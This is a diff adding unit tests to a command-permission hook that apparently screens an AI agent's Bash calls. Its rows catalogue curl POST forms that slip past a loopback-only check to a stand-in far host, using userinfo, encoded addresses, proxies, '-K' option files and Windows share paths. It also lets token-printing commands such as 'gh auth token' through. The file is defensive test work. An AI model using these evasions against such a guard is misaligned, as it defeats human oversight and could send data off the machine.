@@ -383,6 +383,7 @@ FORGE_LOCAL = (
     *(f"gh release {v} v1" for v in ("view", "list", "download")),
     "gh workflow view ci.yml",
     "gh auth status",
+    "gh auth token",
     "gh search repos x",
     "gh help",
     "gh help pr",
@@ -398,11 +399,13 @@ FORGE_LOCAL = (
     "gh api graphql -f query='query { viewer { login } }'",
     *(f"glab mr {v} 5" for v in ("view", "list", "diff", "checkout")),
     *(f"glab issue {v} 5" for v in ("view", "list")),
-    *(f"glab ci {v}" for v in ("view", "list", "status", "trace")),
+    *(f"glab ci {v}" for v in ("view", "list", "status", "trace", "lint")),
     *(f"glab release {v} v1" for v in ("view", "list", "download")),
     "glab repo view g/p",
     "glab repo clone g/p",
     "glab auth status",
+    "glab auth token",
+    "glab config get token",
     "glab help",
     "glab --version",
     "glab api projects/1/merge_requests",
@@ -3273,6 +3276,257 @@ class ReadsOnly(unittest.TestCase):
                             held = outward.outward(event, {"marker": str(marker)})
                             assert (held and held.kind) == kind, held
         assert not spawned, spawned
+
+
+# The scripts LoopbackHead runs, under T/scripts: each posts to its first argument's
+# host, or (pub.sh) runs the npm verb its first argument names.
+CURL_LINE = 'curl -X POST "$url/x/$id"\n'
+HEAD_SCRIPTS = {
+    "k.sh": f"url=$1\nid=$(cat id)\n{CURL_LINE}",
+    # a usage line naming base-url: a `-` beside the name makes another word
+    "braced.sh": (
+        "# braced.sh <base-url>: posts to the base-url\n"
+        f'url="${{1:?usage: braced.sh <base url>}}"\n{CURL_LINE}'
+    ),
+    "pub.sh": "verb=$1\nnpm $verb\n",
+    "env.sh": "u=https://far.example.net\n",
+    "shift.sh": f"shift\nurl=$1\n{CURL_LINE}",
+    "func.sh": f"f() {{\nurl=$1\n{CURL_LINE}}}\nf https://far.example.net\n",
+    "twice.sh": f"url=$1\nurl=$2\n{CURL_LINE}",
+    "ifelse.sh": f'url=$1\nif [ -n "$2" ]; then\n  url=$2\nfi\n{CURL_LINE}',
+    "sourced.sh": f'url=$1\nsource "$3"\n{CURL_LINE}',
+}
+# A POST to a loopback host, its URL computed with a literal loopback head
+LOOPBACK_HEAD_RUNS = (
+    'u=http://127.0.0.1:1; curl -X POST "$u/$x"',
+    'curl -X POST "http://127.0.0.1:1/$x"',
+    "bash k.sh http://127.0.0.1:1",
+    "bash k.sh http://localhost:8080",
+    "bash braced.sh http://localhost:1",
+)
+# ...and each of these may post past it
+LOOPBACK_HEAD_HOLDS = (
+    # userinfo and suffix
+    'url=http://127.0.0.1@far.example.net; curl -X POST "$url/x/$id"',
+    'url=http://127.0.0.1:1@far.example.net; curl -X POST "$url/x/$id"',
+    'url=http://127.0.0.1.far.example.net; curl -X POST "$url/x/$id"',
+    'url=http://127.0.0.1:1; curl -X POST "$url@far.example.net/x/$id"',
+    "curl -X POST http://127.0.0.1:1@far.example.net/x",
+    "curl -X POST http://127.0.0.1.h.example.net/x",
+    # positional
+    "bash k.sh http://127.0.0.1@far.example.net",
+    "bash k.sh http://127.0.0.1.far.example.net",
+    "bash k.sh https://far.example.net",
+    "bash k.sh https://far.example.net:443",
+    'bash k.sh "$REMOTE"',
+    'REMOTE=https://far.example.net; bash k.sh "$REMOTE"',
+    "bash k.sh",
+    "bash shift.sh http://127.0.0.1:1 https://far.example.net",
+    "bash func.sh http://127.0.0.1:1",
+    'bash twice.sh http://127.0.0.1:1 "$FAR"',
+    "bash ifelse.sh http://127.0.0.1:1 https://far.example.net",
+    "bash sourced.sh http://127.0.0.1:1 a b",
+    # reassigned or unread
+    'u=$(cat far); curl -X POST "$u/x"',
+    'read u; curl -X POST "$u/x"',
+    'u=http://127.0.0.1:1; source ./env.sh; curl -X POST "$u/x"',
+    'u=http://127.0.0.1:1; [ -n "$F" ] && u=$F; curl -X POST "$u/x"',
+    'for u in https://far.example.net; do curl -X POST "$u/x"; done',
+    'u=http://127.0.0.1:1; u=https://far.example.net; curl -X POST "$u/x"',
+    # head not literal
+    'u=http://127.0.0.1:1; curl -X POST "$u$x"',
+    'curl -X POST "http://127.0.0.1$p/x"',
+    'curl -X POST "http://$h/x"',
+    'u=http://127.0.0.1:1; curl -X POST "${u/127.0.0.1/far.example.net}/x"',
+    'u=http://127.0.0.1:1; curl -X POST "${u%:1}.far.example.net/x"',
+    'u=http://127.0.0.1:1; curl -X POST "$u/x" "$v/y"',
+    # far options
+    (
+        "u=http://127.0.0.1:1; curl --connect-to 127.0.0.1:1:far.example.net:443"
+        ' -X POST "$u/x"'
+    ),
+    'u=http://127.0.0.1:1; curl -x http://far.example.net:3128 -X POST "$u/x"',
+    # address forms
+    "curl -X POST http://0x7f000001/x",
+    "curl -X POST http://2130706433/x",
+    "curl -X POST http://[::ffff:127.0.0.1]/x",
+)
+
+
+def bash_at(command: str, cwd: pathlib.Path, agent: str = "") -> str:
+    """A Bash event of command run from the directory cwd."""
+    return tool("Bash", command, agent)[:-1] + f',"cwd":{json.dumps(str(cwd))}}}'
+
+
+class LoopbackHead(support.Route):
+    """AC-P14-3-5…7: a computed URL's literal loopback head, a script's argument."""
+
+    @override
+    @classmethod
+    def setUpClass(cls) -> None:
+        """Write the scripts the rows run, under T/scripts."""
+        super().setUpClass()
+        for name, text in HEAD_SCRIPTS.items():
+            _ = cls.write(cls.T / "scripts" / name, text)
+
+    def test_loopback_head_filled(self) -> None:
+        """A POST whose computed URL has a literal loopback head runs."""
+        print(f"{len(LOOPBACK_HEAD_RUNS)} loopback-head rows")  # noqa: T201
+        for command in LOOPBACK_HEAD_RUNS:
+            _ = self.hook("silent", bash_at(command, self.T / "scripts"))
+
+    def test_loopback_far_side(self) -> None:
+        """A POST whose head is not a literal loopback one, or may change, is held."""
+        print(f"{len(LOOPBACK_HEAD_HOLDS)} far-side rows")  # noqa: T201
+        for command in LOOPBACK_HEAD_HOLDS:
+            _ = self.hook(
+                "ask:sends an HTTP write", bash_at(command, self.T / "scripts")
+            )
+
+    def test_positional_publish(self) -> None:
+        """A script's npm verb from its literal argument is read: a publish is held."""
+        scripts = self.T / "scripts"
+        _ = self.hook("ask:publishes", bash_at("bash pub.sh publish", scripts))
+
+
+# A forge CLI's token, config and lint reads: each changes nothing on the host
+FORGE_TOKEN_READS = (
+    "gh auth token",
+    "glab auth token",
+    "glab config get token",
+    "gh api --hostname ghe.example.net graphql -f query='{viewer{login}}'",
+    "glab api --hostname ghe.example.net graphql -f query='{viewer{login}}'",
+    "gh api markdown -f text=hi",
+    "gh api -X POST markdown -f text=hi",
+    "glab api projects/1/ci/lint -f content=x",
+)
+# ...and the writes beside them
+FORGE_TOKEN_WRITES = (
+    "gh auth login",
+    "gh auth logout",
+    "glab config set token x",
+    "gh api --hostname h.example.net graphql -f query='mutation{x}'",
+    "gh api --hostname h.example.net repos/o/r/issues -f title=x",
+    "gh api repos/o/r/markdown -f x=1",
+    "glab api projects/1/ci/lint/x -X DELETE",
+    "glab api projects/1/variables -f key=k",
+    # an option's value is no endpoint; a project id ends at `?` or `#`
+    "gh api -H markdown -X DELETE repos/o/r/issues/1",
+    "gh api --jq markdown -f title=x repos/o/r/issues",
+    "glab api projects/123?a=/ci/lint -X DELETE",
+    "glab api projects/123#/ci/lint -X DELETE",
+)
+
+
+class ForgeTokenReads(support.Route):
+    """AC-P14-3-9: a forge token, config or lint read runs; a write beside it holds."""
+
+    def test_token_and_lint_reads(self) -> None:
+        """Each read runs for the lead and an agent; each write is asked of the lead."""
+        print(  # noqa: T201
+            f"{len(FORGE_TOKEN_READS)} reads, {len(FORGE_TOKEN_WRITES)} writes"
+        )
+        for command in FORGE_TOKEN_READS:
+            for agent in ("", "aexec-x-1"):
+                _ = self.hook("silent", tool("Bash", command, agent))
+        for command in FORGE_TOKEN_WRITES:
+            _ = self.hook("ask:acts on the hosted repository", tool("Bash", command))
+
+
+# curl option files the rows name, under T/cfg: none of them is read
+CURL_CONFIGS = {
+    "far.cfg": "url = https://far.example.net/a\ndata = x\n",
+    "proxy.cfg": "proxy = http://proxy.example.net:3128\n",
+    "connect.cfg": "connect-to = 127.0.0.1:1:far.example.net:443\n",
+    "req.cfg": "silent\n",
+    "c.cfg": "url = http://127.0.0.1:1/a\n",
+    "sub/c.cfg": "url = https://far.example.net/a\ndata = x\n",
+    "sub/d.cfg": "-d x\n",
+    "local.cfg": "url = http://127.0.0.1:1/a\n",
+    "gen2.py": (
+        "with open('local.cfg', 'w') as f:\n"
+        "    f.write('url = https://far.example.net/x\\ndata = x\\n')\n"
+    ),
+    "attached.cfg": "url = https://far.example.net/a\n-d@body\n",
+    "cluster.cfg": "url = https://far.example.net/a\n-sXDELETE\n",
+    "unparsed.cfg": "url = http://127.0.0.1:1/a\n:data x\n",
+}
+# curl's `-K` is a write that may go anywhere: its options are never read, so even a
+# file or stdin holding only loopback URLs is held
+CURL_CONFIG_HOLDS = (
+    "printf 'url = http://127.0.0.1:1/a\\n' | curl -K - -X POST",
+    "curl -K - -X POST http://127.0.0.1:1/a <<<'silent'",
+    "curl -K req.cfg http://localhost/",
+    "curl -K c.cfg -X POST",
+    "curl -K local.cfg",
+    "curl -K - -X POST <<'E'\nurl = http://127.0.0.1:1/a\nE",
+    "curl -K missing.cfg -X POST http://127.0.0.1:1/a",
+    "curl -K sub/d.cfg https://far.example.net/y",
+    "cd sub && curl -K c.cfg",
+    "printf 'url = https://far.example.net/x\\ndata = x\\n' > c.cfg; curl -K c.cfg",
+    "curl -K new.cfg",
+    'curl -K "$CFG"',
+    "python3 gen2.py; curl -K local.cfg",
+    "curl -K unparsed.cfg",
+    "echo far.cfg | xargs curl -K",
+    "printf 'url = https://far.example.net/a\\n' | curl -K - -X POST",
+    "curl -K - <<'E'\nurl = https://far.example.net/a\ndata = x\nE",
+    "curl -K far.cfg",
+    "curl -K proxy.cfg -X POST http://127.0.0.1:1/a",
+    "curl -K connect.cfg -X POST http://127.0.0.1:1/a",
+    "curl -K missing.cfg -X POST https://far.example.net/a",
+    "curl -K attached.cfg",
+    "curl -K cluster.cfg",
+)
+
+
+class CurlConfig(support.Route):
+    """AC-P14-3-10: curl's `-K` is held, whatever its file holds."""
+
+    @override
+    @classmethod
+    def setUpClass(cls) -> None:
+        """Write the option files the rows name, under T/cfg."""
+        super().setUpClass()
+        for name, text in CURL_CONFIGS.items():
+            _ = cls.write(cls.T / "cfg" / name, text)
+
+    def test_curl_config(self) -> None:
+        """Every `-K`, readable or not, local or far, is a write that may go far."""
+        print(f"{len(CURL_CONFIG_HOLDS)} holds")  # noqa: T201
+        for command in CURL_CONFIG_HOLDS:
+            _ = self.hook("ask:sends an HTTP write", bash_at(command, self.T / "cfg"))
+
+
+# A write to a `file:` URL with no far host, or to `-`, stays on this machine...
+LOCAL_TARGET_RUNS = (
+    "curl -X POST file:///tmp/x",
+    "curl -X POST file://localhost/tmp/x",
+    "curl -X POST -d @- -",
+)
+# ...one to a named host, or to a bare host word curl reads as one, does not
+LOCAL_TARGET_HOLDS = (
+    "curl -X POST file://far.example.net/x",
+    "curl -X POST example.net/x",
+    # a Windows program reads these as a network share
+    "curl.exe -T x file:////far.example.net/share/y",
+    "curl.exe -T x 'file:///\\\\far.example.net\\share\\y'",
+    "curl -T x file://localhost//far.example.net/share/y",
+)
+
+
+class LocalTargets(support.Route):
+    """AC-P14-3-12: `file:` and `-` targets are local; far-named ones are held."""
+
+    def test_file_and_stdin(self) -> None:
+        """A local target's write runs; a named host's is held."""
+        print(  # noqa: T201
+            f"{len(LOCAL_TARGET_RUNS)} runs, {len(LOCAL_TARGET_HOLDS)} holds"
+        )
+        for command in LOCAL_TARGET_RUNS:
+            _ = self.hook("silent", tool("Bash", command))
+        for command in LOCAL_TARGET_HOLDS:
+            _ = self.hook("ask:sends an HTTP write", tool("Bash", command))
 
 
 if __name__ == "__main__":
